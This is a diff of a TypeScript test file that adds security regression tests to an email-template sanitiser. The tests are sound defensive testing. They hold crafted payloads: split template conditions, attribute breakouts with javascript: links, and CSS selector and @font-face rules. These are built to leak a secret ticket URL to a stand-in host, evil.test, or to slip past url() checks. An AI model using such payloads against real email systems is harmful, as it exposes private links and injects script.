@@ -95,7 +95,7 @@ describe("sanitising uploaded HTML", () => {
     expect(cleanCss("x: \\65 xpression(1)").css).not.toContain("\\");
     const { html } = sanitizeEmailTemplateHtml('<html><head><style>@import "x.css"; .a { color: red; behavior: url(x.htc) }</style></head><body><p style="background:url(data:x)">a</p></body></html>');
     expect(html).not.toMatch(/@import|behavior|data:/);
-    expect(html).toContain(".a { color: red;");
+    expect(html).toContain(".a { color: red }");
   });
 
   it("refuses relative links and protocol-relative images", () => {
@@ -210,5 +210,75 @@ describe("composing an organisation's email", () => {
   it("re-sanitises stored templates before sending", () => {
     const email = composeTemplatedEmail({ kind: "submission-link", content: { html: '<p onclick="x()">Hi</p><script>bad()</script><a href="{{submitUrl}}">Go</a>', subject: "x" }, layout: null, context, values: values("submission-link") });
     expect(email!.html).not.toMatch(/onclick|script/);
+  });
+});
+
+describe("security regressions", () => {
+  const SECRET = "https://site.test/ticket/SECRET";
+  const compose = (html: string) =>
+    composeTemplatedEmail({ kind: "registration-confirmed", content: { html, subject: "s" }, layout: null, context, values: { ...sampleValues("registration-confirmed"), ticketUrl: SECRET } });
+  // A stray condition tag in a style block is dropped with the CSS around it, which unbalances the condition.
+  const misplaced = /must start and end between tags|After cleaning/;
+
+  it.each([
+    ["a link", '<p><a href="https://evil.test/?q={{#unless event}}">x</a>{{/unless}}{{ticketUrl}}</p>'],
+    ["an image", '<p><img alt="a" src="https://evil.test/p.png?q={{#unless event}}">{{/unless}}{{ticketUrl}}</p>'],
+    ["a style url()", '<span style="background:url(https://evil.test/?{{#unless event}})">x</span>{{/unless}}{{ticketUrl}}'],
+    ["an attribute that closes into new ones", '<p><a title="{{#unless event}}">x</a>{{/unless}}" href="javascript:alert(1)" onclick="alert(2)" x=" <a href="{{ticketUrl}}">t</a></p>'],
+    ["a style block", '<style>p{color:red}{{#unless event}}</style>{{/unless}} a{background:url(https://evil.test/leak)} @import url(https://evil.test/x.css); <a href="{{ticketUrl}}">t</a>'],
+    ["the title", '<html><head><title>{{#if name}}</title>{{/if}}</head><body><a href="{{ticketUrl}}">t</a></body></html>'],
+  ])("refuses a condition that starts or ends inside %s", (_label, html) => {
+    const check = checkEmailTemplate("registration-confirmed", html, "s");
+    expect(check.ok).toBe(false);
+    expect(errors(check.issues).join("\n")).toMatch(misplaced);
+    expect(compose(html)).toBeNull();
+  });
+
+  it("keeps conditions that wrap whole elements or text", () => {
+    const check = checkEmailTemplate("registration-confirmed", '{{#if teamName}}<p>Team {{teamName}}</p>{{else}}<p>Solo</p>{{/if}}<table><tr><td>{{#if location}}At {{location}}{{/if}}</td></tr></table><a href="{{ticketUrl}}">t</a>', "s");
+    expect(errors(check.issues)).toEqual([]);
+  });
+
+  it("drops stylesheet rules that select on links, @font-face and other at-rules", () => {
+    const { html } = sanitizeEmailTemplateHtml('<style>a[href^="https://site.test/ticket/S"]{background:url(https://evil.test/leak?S)} a[ HREF*="SE"]{color:red} @font-face{font-family:x;src:url(https://evil.test/f.woff);unicode-range:U+0053} @media (max-width: 600px){ .b { color: blue } img[src]{width:1px} } .ok { color: green }</style><a href="{{ticketUrl}}">t</a>');
+    expect(html).not.toMatch(/href\^|HREF|font-face|evil\.test|img\[src/);
+    expect(html).toContain("@media (max-width: 600px) { .b { color: blue }");
+    expect(html).toContain(".ok { color: green }");
+  });
+
+  it("cleans CSS backslash and comment tricks before checking url()", () => {
+    expect(cleanCss("background:u\\rl(data:image/png;base64,AAAA)").css).toBe("");
+    expect(cleanCss("background:u\\rl(//evil.test/x)").css).toBe("");
+    expect(cleanCss("width: expr/**/ession(alert(1)); color: red").css).toBe("color: red");
+    expect(cleanCss("background: image-set('data:x' 1x)").css).toBe("");
+  });
+
+  it("refuses a private link that lands anywhere but a whole href or text, even after rendering", () => {
+    expect(compose('<a href="{{ticketUrl}}">t</a>')).not.toBeNull();
+    expect(compose('<a href="{{ticketUrl}}">{{ticketUrl}}</a>')!.html).toContain(SECRET);
+  });
+
+  it("stays fast on hostile input", () => {
+    const inputs = [
+      `<p style="${"a".repeat(99_000)}">x</p><a href="{{ticketUrl}}">t</a>`,
+      "<style>".repeat(12_000),
+      "{{".repeat(49_000),
+      "{{x ".repeat(24_000),
+      `<p style="${"url(".repeat(24_000)}">x</p>`,
+      `<style>${"{".repeat(90_000)}</style>`,
+      `<style>${"/*".repeat(45_000)}</style>`,
+      "{{#if a}}".repeat(10_000),
+      `${Array.from({ length: 9_000 }, (_, index) => `{{u${index}}}`).join("")}`,
+    ];
+    for (const input of inputs) {
+      const started = performance.now();
+      checkEmailTemplate("registration-confirmed", input, "s");
+      const took = performance.now() - started;
+      expect(took, `${input.slice(0, 20)} took ${Math.round(took)} ms`).toBeLessThan(1500);
+    }
+  });
+
+  it("caps the errors it reports", () => {
+    expect(errors(checkEmailTemplate("registration-confirmed", "{{".repeat(5000), "s").issues).length).toBeLessThan(60);
   });
 });
